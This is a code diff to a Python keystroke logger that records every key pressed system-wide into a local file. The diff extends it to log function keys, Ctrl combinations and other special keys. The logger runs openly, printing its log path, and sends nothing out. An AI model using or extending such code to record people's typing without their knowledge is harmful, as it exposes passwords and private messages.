@@ -17,9 +17,12 @@ def start_keypen_listener(log_path: Path | str = "log.txt") -> Listener:
         "\x18": "X",
     }
 
-    def _append(text: str) -> None:
+    def _append(text: str, is_special: bool = False) -> None:
         with target.open("a", encoding="utf-8") as f:
-            f.write(text)
+            if is_special:
+                f.write(f" {text} ")
+            else:
+                f.write(text)
 
     def write_to_file(key):
         nonlocal ctrl_count
@@ -31,26 +34,41 @@ def start_keypen_listener(log_path: Path | str = "log.txt") -> Listener:
         if ctrl_count > 0 and isinstance(key, KeyCode):
             char = key.char or ""
             if char in CTRL_CHAR_MAP:
-                _append(f"[cntrl+{CTRL_CHAR_MAP[char]}]")
+                _append(f"[cntrl+{CTRL_CHAR_MAP[char]}]", is_special=True)
             elif char.lower() in ("c", "v", "x"):
-                _append(f"[cntrl+{char.upper()}]")
+                _append(f"[cntrl+{char.upper()}]", is_special=True)
             return
 
         letter = str(key).replace("'", "")
 
+        # Function keys F1-F12 -> [fn+F1] ... [fn+F12]
+        if letter.startswith("Key.f") and letter[5:].isdigit():
+            n = int(letter[5:])
+            if 1 <= n <= 12:
+                _append(f"[fn+F{n}]", is_special=True)
+                return
+
         if letter == "Key.space":
-            letter = " "
-        elif letter == "Key.backspace":
-            letter = "[BACKSPACE]"
-        elif letter == "Key.enter":
-            letter = "\n"
-        elif letter in (
+            _append(" ")
+            return
+        if letter == "Key.backspace":
+            _append("[BACKSPACE]", is_special=True)
+            return
+        if letter == "Key.enter":
+            _append("\n")
+            return
+        if letter in (
             "Key.shift",
             "Key.shift_l",
             "Key.shift_r",
             "Key.caps_lock",
         ):
-            letter = ""
+            return
+
+        # Other special Key.* names -> spaced bracket token
+        if letter.startswith("Key."):
+            _append(f"[{letter[4:].upper()}]", is_special=True)
+            return
 
         _append(letter)
 
@@ -69,7 +87,7 @@ if __name__ == "__main__":
 
     log_path = Path(sys.argv[1]) if len(sys.argv) > 1 else Path("log.txt")
     print(f"Logging to: {log_path.resolve()}")
-    print("Type in ANOTHER window to test Ctrl+C. Ctrl+C here stops.\n")
+    print("Type in ANOTHER window to test Ctrl+C and F1-F12. Ctrl+C here stops.\n")
 
     _listener = start_keypen_listener(log_path)
     try:
